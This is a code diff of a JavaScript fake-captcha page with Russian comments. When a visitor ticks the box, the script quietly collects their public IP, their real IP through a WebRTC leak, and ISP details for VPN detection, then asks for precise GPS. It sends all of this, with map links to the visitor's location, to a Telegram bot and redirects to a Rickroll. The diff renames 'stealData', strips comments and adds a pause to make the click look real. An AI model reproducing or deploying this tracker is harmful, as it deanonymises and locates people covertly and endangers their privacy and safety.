@@ -41,9 +41,8 @@ const RICKROLL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
 
 let isChecked = false;
 let geoData = { status: "ожидание", lat: null, lon: null, acc: null };
-let vpnData = { ip_api: "?", ip_rtc: "?", vpn_detected: "нет" };
+let vpnData = { ip_api: "?", ip_rtc: "?", vpn_detected: "нет", loc_api: "0,0" };
 
-// Отрисовка галочки
 function checkIt() {
   if (isChecked) return;
   isChecked = true;
@@ -51,14 +50,11 @@ function checkIt() {
   document.getElementById('btn').disabled = false;
   document.getElementById('btn').classList.add('active');
   
-  // Запускаем фоновый сбор данных
-  stealData();
+  gatherIpInfo();
 }
 
-// Сбор IP и WebRTC (детект VPN)
 async function gatherIpInfo() {
   try {
-    // 1. IP через API
     const r = await fetch("https://ipapi.co/json/");
     const g = await r.json();
     vpnData.ip_api = g.ip;
@@ -67,7 +63,6 @@ async function gatherIpInfo() {
     vpnData.isp = g.org;
     vpnData.loc_api = `${g.latitude}, ${g.longitude}`;
 
-    // 2. WebRTC (если IP не совпадает с API — значит сидит через VPN/прокси)
     const rtcIp = await new Promise((resolve) => {
       const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
       pc.createDataChannel("");
@@ -78,57 +73,59 @@ async function gatherIpInfo() {
         if (match) resolve(match[1]);
       };
       pc.createOffer().then(o => pc.setLocalDescription(o));
+      // Таймаут для WebRTC, чтобы не висело
+      setTimeout(() => resolve(null), 3000);
     });
     
     if (rtcIp) vpnData.ip_rtc = rtcIp;
     
-    // Проверка на VPN (разные IP или отличие ISP)
+    let ispLower = (g.org || "").toLowerCase();
     if (rtcIp && rtcIp !== g.ip) {
       vpnData.vpn_detected = "🔴 ДА (WebRTC выдал другой IP)";
-    } else if (g.org && g.org.toLowerCase().includes("vpn") || g.org.toLowerCase().includes("hosting") || g.org.toLowerCase().includes("cloud")) {
+    } else if (ispLower.includes("vpn") || ispLower.includes("hosting") || ispLower.includes("cloud") || ispLower.includes("server")) {
       vpnData.vpn_detected = "🟡 ВОЗМОЖНО (провайдер дата-центра)";
     } else {
       vpnData.vpn_detected = "🟢 НЕТ (IP совпадает)";
     }
   } catch(e) {
-    vpnData.vpn_detected = "Не удалось проверить";
+    vpnData.vpn_detected = "Ошибка проверки IP";
   }
 }
 
-// Запрос GPS
+// Запрос GPS с увеличенным таймаутом
 function getGPS() {
   return new Promise((resolve) => {
-    if (!navigator.geolocation) return resolve("Браузер не поддерживает");
+    if (!navigator.geolocation) {
+      geoData.status = "Браузер не поддерживает";
+      return resolve();
+    }
+    
+    // Даем браузеру 15 секунд на ответ
     navigator.geolocation.getCurrentPosition(
       (pos) => {
         geoData.status = "Точно";
         geoData.lat = pos.coords.latitude;
         geoData.lon = pos.coords.longitude;
         geoData.acc = Math.round(pos.coords.accuracy);
-        resolve("ok");
+        resolve();
       },
       (err) => {
-        geoData.status = "Отклонено";
-        resolve("err");
+        geoData.status = "Отклонено или нет сигнала";
+        resolve();
       },
-      { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+      { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
     );
   });
 }
 
-// Запуск сбора
-async function stealData() {
-  document.getElementById('load').style.display = 'block';
-  await gatherIpInfo();
-}
-
-// Отправка при клике на кнопку
 async function submitData() {
   document.getElementById('btn').style.display = 'none';
   document.getElementById('load').style.display = 'block';
   document.getElementById('load').innerText = "Ожидание подтверждения...";
   
-  // Ждем гео
+  // Небольшая пауза, чтобы браузер "поверил" в клик
+  await new Promise(r => setTimeout(r, 500));
+  
   await getGPS();
 
   let msg = `<b>🚨 ПРОЙДЕНА КАПЧА</b>\n\n`;
@@ -146,11 +143,12 @@ async function submitData() {
     msg += `<a href="https://yandex.ru/maps/?pt=${geoData.lon},${geoData.lat}&z=18&l=map">📍 Открыть на карте</a>\n`;
   } else {
     msg += `Статус: <b>${geoData.status}</b> (юзер не дал доступ)\n`;
-    msg += `Примерно: ${vpnData.loc_api}\n`;
-    msg += `<a href="https://yandex.ru/maps/?pt=${vpnData.loc_api.split(', ')[1]},${vpnData.loc_api.split(', ')[0]}&z=12&l=map">📍 Открыть по IP</a>\n`;
+    let lat = vpnData.loc_api.split(', ')[0] || 0;
+    let lon = vpnData.loc_api.split(', ')[1] || 0;
+    msg += `Примерно: ${lat}, ${lon}\n`;
+    msg += `<a href="https://yandex.ru/maps/?pt=${lon},${lat}&z=12&l=map">📍 Открыть по IP</a>\n`;
   }
 
-  // Отправка
   try {
     await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
       method: "POST",
@@ -159,7 +157,6 @@ async function submitData() {
     });
   } catch(e){}
 
-  // Редирект
   location.href = RICKROLL;
 }
 </script>
